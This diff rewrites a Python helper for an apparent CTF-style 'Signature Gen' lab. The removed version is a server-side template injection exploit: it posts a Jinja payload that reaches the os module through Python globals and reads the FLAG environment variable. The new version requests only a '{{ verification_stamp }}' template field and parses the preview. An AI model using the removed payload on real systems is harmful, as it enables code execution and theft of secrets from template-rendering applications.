@@ -1,28 +1,51 @@
-import sys
-import re
-import urllib.request
-import urllib.parse
+"""Read the Signature Gen simulation's verification stamp from a Whale URL."""
+import argparse
+from html.parser import HTMLParser
+from urllib.parse import urlencode
+from urllib.request import urlopen
+
+
+class PreviewParser(HTMLParser):
+    def __init__(self):
+        super().__init__()
+        self.in_preview = False
+        self.parts = []
+
+    def handle_starttag(self, tag, attrs):
+        if tag == "pre" and dict(attrs).get("id") == "signature-preview":
+            self.in_preview = True
+
+    def handle_endtag(self, tag):
+        if tag == "pre":
+            self.in_preview = False
+
+    def handle_data(self, text):
+        if self.in_preview:
+            self.parts.append(text)
+
 
 def main():
-    target = sys.argv[1] if len(sys.argv) > 1 else "http://localhost:8080"
-    
-    payload = "{{ self.__init__.__globals__.__builtins__.__import__('os').environ['FLAG'] }}"
-    
-    data = urllib.parse.urlencode({'signature_text': payload}).encode('utf-8')
-    req = urllib.request.Request(target, data=data, method='POST')
-    
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("url", help="HTTP(S) URL shown by Whale for this instance")
+    args = parser.parse_args()
+    if not args.url.startswith(("http://", "https://")):
+        parser.error("expected an HTTP(S) instance URL")
+
+    field = "{{ verification_stamp }}"
+    data = urlencode({"signature_text": field}).encode()
     try:
-        with urllib.request.urlopen(req) as response:
-            html = response.read().decode('utf-8')
-            flag_match = re.search(r"flag\{[a-zA-Z0-9_\-]+\}", html)
-            if flag_match:
-                print(f"[+] Exploit successful! Flag: {flag_match.group(0)}")
-                sys.exit(0)
-            print("[-] Target page loaded but no flag found.")
-            sys.exit(1)
-    except Exception as e:
-        print(f"[-] Connection failed: {e}")
-        sys.exit(1)
+        with urlopen(args.url, data=data, timeout=10) as response:
+            html = response.read().decode("utf-8")
+    except (OSError, ValueError) as error:
+        parser.exit(1, f"Could not read the preview: {error}\n")
+    preview = PreviewParser()
+    preview.feed(html)
+    preview.close()
+    stamp = "".join(preview.parts)
+    if not stamp or stamp == field:
+        parser.exit(1, "The instance did not return a verification stamp.\n")
+    print(stamp)
+
 
 if __name__ == "__main__":
     main()
